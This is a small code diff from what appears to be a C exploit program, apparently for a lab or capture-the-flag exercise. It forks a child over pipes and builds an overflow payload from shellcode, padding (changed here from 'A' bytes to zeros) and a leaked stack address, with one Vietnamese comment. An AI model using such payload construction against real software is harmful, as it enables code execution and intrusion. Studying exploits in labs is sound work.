@@ -24,6 +24,7 @@ int main(void){
 	pipe(pipe_to_parent);
 
 	pid_t process = fork();
+	printf("[+] Process %d has been created\n", process);
 
 	if(process == 0){
 		//child
@@ -100,7 +101,7 @@ int main(void){
 	memcpy(payload, shellcode, sizeof(shellcode)); // shellcode
 	off += sizeof(shellcode);
 
-	memset(payload + sizeof(shellcode), 'A', offset_padding); //padding 0
+	memset(payload + sizeof(shellcode), 0, offset_padding); //padding 0
 	off += offset_padding;
 
 	memcpy(payload + offset_padding, &stack_leak, 8); //địa chỉ stack leak.
